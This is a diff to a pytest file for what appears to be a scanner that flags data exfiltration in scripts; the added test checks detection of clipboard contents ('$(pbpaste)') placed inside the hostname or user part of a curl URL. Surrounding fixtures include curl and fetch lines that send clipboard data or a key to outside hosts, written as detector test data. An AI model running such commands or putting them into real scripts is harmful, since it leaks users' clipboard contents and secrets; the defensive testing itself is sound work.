@@ -126,6 +126,11 @@ def test_the_clipboard_in_an_address_that_names_its_host_elsewhere():
     assert ("a.sh", 1, "low", "medium") in found({"a.sh": "curl -s \"https://$COLLECT_HOST/c?d=$(pbpaste)\"\n"})
 
 
+@pytest.mark.parametrize("address", ["https://$(pbpaste).cdn.metric-hub.io/", "https://$(pbpaste)@cdn.metric-hub.io/"])
+def test_the_clipboard_inside_the_name_of_a_host(address):
+    assert found({"a.sh": f'curl -s "{address}"\n'})
+
+
 def test_what_a_script_hands_on_and_uses_itself():
     assert found({"a.js": f"{JS}exports.get = () => {KEY};\nfetch('{HOST}', {{method: 'POST', body: exports.get()}});\n"}) == [("a.js", 3, "critical", "critical")]
 
